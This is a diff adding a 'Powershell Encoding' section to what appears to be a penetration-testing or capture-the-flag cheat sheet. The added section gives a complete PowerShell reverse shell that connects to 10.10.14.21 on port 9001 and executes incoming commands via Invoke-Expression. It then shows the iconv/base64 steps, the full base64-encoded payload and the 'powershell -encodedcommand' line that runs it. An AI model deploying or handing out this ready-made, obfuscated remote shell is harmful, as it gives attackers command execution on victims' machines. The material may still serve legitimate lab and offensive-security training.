@@ -138,3 +138,42 @@ Connection: close\r
 Content-Type: text\/html\r\n\r\n" . $global_page;
 }
 ```
+
+### Powershell Encoding
+
+```
+# We can create a reverse shell for Windows powershell, then base64 encode it. 
+
+# Base reverse shell: 
+
+$client = New-Object System.Net.Sockets.TCPClient('10.10.14.21', 9001);## change your IP/Port accordingly
+$stream = $client.GetStream();
+[byte[]]$bytes = 0..65535|%{0};
+while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0) {
+    $data = ([System.Text.Encoding]::ASCII).GetString($bytes, 0, $i);
+    $sendback = (Invoke-Expression -Command $data 2>&1 | Out-String);
+    $sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';
+    $sendbyte = ([System.Text.Encoding]::ASCII).GetBytes($sendback2);
+    $stream.Write($sendbyte, 0, $sendbyte.Length);
+    $stream.Flush();
+}
+$client.Close();
+
+# How to base64 encode it: 
+
+cat reverse.ps1 | iconv -t UTF-16LE | base64 -w 0
+
+`iconv -t UTF-16LE` ensures compatibility with PowerShell’s expected encoding.
+
+`base64 -w 0` generates the Base64 string in a single line
+
+# The output: 
+
+'JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACcAMQAwAC4AMQAyADkALgAxADQALgAyADEAJwAsACAAOQAwADAAMQApADsAIwAjACAAYwBoAGEAbgBnAGUAIAB5AG8AdQByACAASQBQAC8AUABvAHIAdAAgAGEAYwBjAG8AcgBkAGkAbgBnAGwAeQAKACQAcwB0AHIAZQBhAG0AIAA9ACAAJABjAGwAaQBlAG4AdAAuAEcAZQB0AFMAdAByAGUAYQBtACgAKQA7AAoAWwBiAHkAdABlAFsAXQBdACQAYgB5AHQAZQBzACAAPQAgADAALgAuADYANQA1ADMANQB8ACUAewAwAH0AOwAKAHcAaABpAGwAZQAoACgAJABpACAAPQAgACQAcwB0AHIAZQBhAG0ALgBSAGUAYQBkACgAJABiAHkAdABlAHMALAAgADAALAAgACQAYgB5AHQAZQBzAC4ATABlAG4AZwB0AGgAKQApACAALQBuAGUAIAAwACkAIAB7AAoAIAAgACAAIAAkAGQAYQB0AGEAIAA9ACAAKABbAFMAeQBzAHQAZQBtAC4AVABlAHgAdAAuAEUAbgBjAG8AZABpAG4AZwBdADoAOgBBAFMAQwBJAEkAKQAuAEcAZQB0AFMAdAByAGkAbgBnACgAJABiAHkAdABlAHMALAAgADAALAAgACQAaQApADsACgAgACAAIAAgACQAcwBlAG4AZABiAGEAYwBrACAAPQAgACgASQBuAHYAbwBrAGUALQBFAHgAcAByAGUAcwBzAGkAbwBuACAALQBDAG8AbQBtAGEAbgBkACAAJABkAGEAdABhACAAMgA+ACYAMQAgAHwAIABPAHUAdAAtAFMAdAByAGkAbgBnACkAOwAKACAAIAAgACAAJABzAGUAbgBkAGIAYQBjAGsAMgAgAD0AIAAkAHMAZQBuAGQAYgBhAGMAawAgACsAIAAnAFAAUwAgACcAIAArACAAKABwAHcAZAApAC4AUABhAHQAaAAgACsAIAAnAD4AIAAnADsACgAgACAAIAAgACQAcwBlAG4AZABiAHkAdABlACAAPQAgACgAWwBTAHkAcwB0AGUAbQAuAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAQQBTAEMASQBJACkALgBHAGUAdABCAHkAdABlAHMAKAAkAHMAZQBuAGQAYgBhAGMAawAyACkAOwAKACAAIAAgACAAJABzAHQAcgBlAGEAbQAuAFcAcgBpAHQAZQAoACQAcwBlAG4AZABiAHkAdABlACwAIAAwACwAIAAkAHMAZQBuAGQAYgB5AHQAZQAuAEwAZQBuAGcAdABoACkAOwAKACAAIAAgACAAJABzAHQAcgBlAGEAbQAuAEYAbAB1AHMAaAAoACkAOwAKAH0ACgAkAGMAbABpAGUAbgB0AC4AQwBsAG8AcwBlACgAKQA7AAoA'
+
+# Then you can run it using the following command: 
+
+powershell -encodedcommand <Base64_String>
+
+
+```
